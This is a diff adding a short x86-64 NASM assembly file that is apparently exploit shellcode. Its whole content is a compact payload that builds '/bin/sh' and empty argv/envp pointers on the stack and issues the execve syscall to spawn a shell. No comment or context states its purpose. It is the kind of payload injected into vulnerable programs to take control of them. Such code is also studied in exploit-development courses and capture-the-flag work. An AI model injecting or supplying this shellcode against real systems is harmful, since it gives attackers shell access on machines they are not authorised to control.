@@ -1,0 +1,17 @@
+BITS 64
+
+section .text
+global _start
+_start:
+	mov rax, "/bin/sh"
+	push rax
+	push rsp
+	pop rdi
+	xor eax, eax
+	push rax
+	mov al, 59
+	push rsp
+	pop rdx
+	push rsp
+	pop rsi
+	syscall
